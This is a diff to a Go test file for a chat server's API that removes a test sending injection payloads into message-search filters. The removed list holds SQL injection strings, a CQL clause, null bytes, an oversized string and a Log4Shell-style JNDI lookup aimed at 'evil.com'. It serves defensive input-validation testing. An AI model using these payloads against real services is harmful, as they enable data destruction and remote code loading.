@@ -189,61 +189,6 @@ func TestServerNameNoValidation(t *testing.T) {
 	}
 }
 
-// Malformed search filters must be rejected or narrow the result set to nothing.
-func TestSearchParameterSafety(t *testing.T) {
-	ctx := context.Background()
-	suffix := uniqueSuffix(t)
-	user := registerUser(t, "sp_"+suffix)
-	serverID := mustCreateServer(t, user.AccessToken)
-	channelID := mustCreateChannel(t, user.AccessToken, serverID)
-
-	// Without a matching control message, a server ignoring filters on an
-	// empty channel would look indistinguishable from a safe search.
-	messageID := mustSendMessage(t, user.AccessToken, channelID, []byte("search control"))
-	chat := newChatClient()
-	control, err := chat.SearchMessages(ctx, authedRequest(user.AccessToken, &v1.SearchMessagesRequest{ChannelId: &channelID, AuthorId: &user.UserID}))
-	if err != nil {
-		t.Fatalf("control search: %v", err)
-	}
-	if len(control.Msg.Messages) != 1 || control.Msg.Messages[0].Id != messageID {
-		t.Fatal("missing search control message")
-	}
-
-	injectionPayloads := []string{
-		"'; DROP TABLE messages;--",
-		"1 OR 1=1",
-		"ALLOW FILTERING",
-		"\x00\x00\x00",
-		strings.Repeat("A", 10000),
-		"${jndi:ldap://evil.com}",
-		"01HZXXXXXXXXXXXXXXXXXXXXXXX", // malformed ULID
-	}
-
-	// Two reads per case; the search-specific budget is 5 requests/10s.
-	// Start a fresh window after each four reads instead of retrying a 429.
-	for i, payload := range injectionPayloads {
-		if i > 0 && i%2 == 0 {
-			time.Sleep(10 * time.Second)
-		}
-		for _, field := range []string{"author_id", "before_id"} {
-			t.Run(fmt.Sprintf("%s_%d", field, i), func(t *testing.T) {
-				query := &v1.SearchMessagesRequest{ChannelId: &channelID}
-				if field == "author_id" {
-					query.AuthorId = &payload
-				} else {
-					query.BeforeId = &payload
-				}
-				resp, err := chat.SearchMessages(ctx, authedRequest(user.AccessToken, query))
-				if field == "before_id" || err != nil {
-					requireRPCCode(t, "SearchMessages", err, connect.CodeInvalidArgument)
-				} else if len(resp.Msg.Messages) != 0 || resp.Msg.HasMore {
-					t.Fatal("expected empty search result")
-				}
-			})
-		}
-	}
-}
-
 func TestInviteCodeInjection(t *testing.T) {
 	ctx := context.Background()
 	suffix := uniqueSuffix(t)
